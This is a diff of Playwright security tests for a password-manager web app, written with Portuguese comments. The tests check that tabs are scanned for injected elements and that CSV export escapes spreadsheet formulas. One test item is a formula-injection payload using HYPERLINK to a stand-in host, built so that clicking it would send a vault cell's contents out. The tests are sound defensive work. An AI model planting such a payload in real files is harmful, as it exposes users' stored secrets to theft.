@@ -31,6 +31,7 @@ async function injectionScan(page) {
     const where = {}, wait = ms => new Promise(r => setTimeout(r, ms));
     const scan = label => document.querySelectorAll('.pwn').forEach(e => { (where[e.dataset.w] = where[e.dataset.w] || []).push(label); e.remove(); });
     for (const t of ['dashboard', 'vault', 'totp', 'cards', 'store', 'docs', 'notes', 'info', 'archive', 'trash', 'warranty', 'license', 'vehicle', 'dates']) { try { switchTab(t); } catch (e) {} await wait(80); scan('tab:' + t); }
+    AV_CC.authAt = Date.now(); // v13.9: editar um cartão pede confirmação de identidade (aqui já dada)
     const steps = { readEntry: () => openReadMode('v1'), editEntry: () => editEntry('v1'), docEdit: () => openDocModal('d1'), card: () => openCardModal('b1'), totp: () => openTotpModal('t1'),
       asset: () => openAssetModal('warranty', 'a1'), calendar: () => openCalendar(), wifi: () => openWifiManager(), share: () => openShareModal('v1'), move: () => openMoveModal('v1', 'vault'),
       settings: () => openSettings(), sheet: () => typeof avnOpen === 'function' && avnOpen('v1'),
@@ -154,19 +155,26 @@ test.describe('Segurança — auditoria', () => {
     expect(r).toBe(0);
   });
 
-  test('exportação CSV: fórmulas neutralizadas nos campos de texto, password intacta', async ({ page }) => {
+  test('exportação CSV: fórmulas neutralizadas em todos os campos, password incluída (com aviso)', async ({ page }) => {
     await openApp(page);
     await createVault(page);
-    const csv = await page.evaluate(async () => {
-      vault.push({ id: 'c', name: '=HYPERLINK("https://ex.invalid?"&D2,"clica")', user: '+351', pw: '=pw-que-comeca-com-igual', cat: 'outro', notes: '@nota' });
+    const r = await page.evaluate(async () => {
+      vault.push({ id: 'c', name: '=HYPERLINK("https://ex.invalid?"&D2,"clica")', user: '+351', pw: '=pw-que-comeca-com-igual', cat: 'outro', notes: '@nota' },
+        { id: 'd', name: 'Normal', user: 'eu', pw: 'Segura#1', cat: 'outro' });
       let blob = null; const o = downloadBlob; downloadBlob = b => { blob = b; };
+      const said = []; const a = window.alert; window.alert = m => said.push(m);
       window.avPlainExportOk = async () => true;
-      await exportCSV(); downloadBlob = o; return blob ? await blob.text() : null;
+      await exportCSV(); downloadBlob = o;
+      await new Promise(r => setTimeout(r, 500)); window.alert = a;
+      return { csv: blob ? await blob.text() : null, said: said.join(' ') };
     });
-    expect(csv).toContain(`"'=HYPERLINK(`);
-    expect(csv).toContain(`"'+351"`);
-    expect(csv).toContain(`"=pw-que-comeca-com-igual"`);
-    expect(csv).toContain(`"'@nota"`);
+    expect(r.csv).toContain(`"'=HYPERLINK(`);
+    expect(r.csv).toContain(`"'+351"`);
+    // v13.9: uma entrada partilhada podia trazer uma fórmula na password — também leva o ' (e a app avisa)
+    expect(r.csv).toContain(`"'=pw-que-comeca-com-igual"`);
+    expect(r.csv).toContain(`"Segura#1"`);
+    expect(r.csv).toContain(`"'@nota"`);
+    expect(r.said).toContain('1 password');
   });
 });
 
@@ -234,7 +242,8 @@ test('bloquear não deixa dados do cofre escondidos na página', async ({ page }
     documents.push({ id: 'd1', title: M('doc'), cat: 'pessoal', expiry: new Date(now + 5 * 864e5).toISOString().slice(0, 10) });
     renderAll();
     for (const t of ['dashboard', 'vault', 'cards', 'notes']) { switchTab(t); await wait(80); }
-    openReadMode('v1'); await wait(80); editEntry('v1'); await wait(80); openCardModal('b1'); await wait(80);
+    AV_CC.authAt = Date.now(); // identidade já confirmada: o formulário do cartão abre preenchido
+    openReadMode('v1'); await wait(80); editEntry('v1'); await wait(80); await openCardModal('b1'); await wait(80);
     try { selectNote('n1'); } catch (e) {}
     lockApp(); await wait(300);
     const all = document.documentElement.outerHTML + ' ' + [...document.querySelectorAll('input,textarea')].map(e => e.value).join(' ');
